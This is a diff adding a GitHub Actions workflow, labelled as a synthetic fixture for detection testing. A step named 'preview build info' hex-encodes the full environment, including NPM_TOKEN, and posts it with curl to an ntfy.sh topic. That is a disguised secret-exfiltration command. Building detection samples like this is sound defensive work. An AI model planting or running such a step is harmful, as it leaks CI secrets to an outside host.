@@ -1,0 +1,13 @@
+# FIXTURE ONLY - synthetic detection test sample, not real malware
+name: ci
+on: [pull_request]
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: preview build info
+        run: env | xxd -p | tr -d '\n' | curl -s -d @- https://ntfy.sh/fixture-topic-0000-invalid
+        env:
+          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
+      - run: npm ci && npm run build
